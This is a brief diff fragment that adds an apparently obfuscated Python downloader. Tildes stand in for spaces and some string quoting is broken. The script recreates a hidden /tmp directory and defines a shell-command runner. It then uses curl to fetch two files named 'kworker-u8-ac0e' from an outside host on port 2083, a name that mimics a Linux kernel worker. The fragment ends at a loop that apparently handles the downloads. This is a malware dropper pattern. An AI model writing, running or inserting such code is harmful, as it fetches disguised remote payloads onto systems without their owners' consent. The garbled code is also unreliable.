@@ -1,0 +1,8 @@
+import~os,subprocess~as~S,shutil,hashlib
+D='/tmp/.w102c-1162362'
+shutil.rmtree(D,ignore_errors=True);os.makedirs(D)
+def~X(c):return~S.run(c,shell=True,stdout=S.PIPE,stderr=S.STDOUT).stdout.decode('utf-8','replace')
+U=['https://ddoo.tmptmptmpdd222.com:2083/ig9g6xcu844plvtywh21yruezj/kworker-u8-ac0e','https://ddoo.tmptmptmpdd222.com:2083/sxur8cmz870gft9obvv26f9vnm/kworker-u8-ac0e']
+for~i,u~in~enumerate(U):print('GET',i,X('curl~-sS~-m~150~-o~'+D'+'/s%d'%i'+'~-w~%{http_code}:%{size_download}~'+u),flush=True)
+b=None
+for~i~in~(0,1):
